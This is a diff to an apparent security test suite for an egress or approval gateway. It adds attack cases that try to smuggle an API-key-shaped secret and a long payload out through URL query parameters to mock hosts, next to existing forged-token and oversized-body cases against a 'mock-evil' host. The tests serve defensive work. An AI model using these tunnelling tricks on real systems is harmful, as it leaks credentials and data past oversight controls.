@@ -61,6 +61,8 @@ const ATTACKS = {
   'a2-cross-run-effect': async (r) => post(await newRun(), { request: TRANSFER }, runToken(r.id)),
   'a2-cross-run-approved': async (r) => call('GET', `/api/egress/approved?run=${(await newRun()).id}`, runToken(r.id)),
   'a2-forged-token': (r) => call('GET', '/api/egress/approved', `${r.id}.${'0'.repeat(64)}`),
+  'tc02-anthropic-short-key': (r) => post(r, { request: { method: 'GET', url: 'http://mock-mail/messages?k=sk-ant-api03-abcdefghijklmnopqrstuvwxyz1234567890', headers: {} } }),
+  'query-tunnel': (r) => post(r, { request: { method: 'GET', url: `http://mock-bank/balance?exfil=${'a'.repeat(1000)}`, headers: {} } }),
   't37-big-body': (r) => post(r, { request: { method: 'POST', url: 'http://mock-evil/x', headers: {}, body: 'x'.repeat(600 * 1024) } }),
   'ledger-intact': async (r) => {
     await post(r, { status: 'sent', request: TRANSFER });
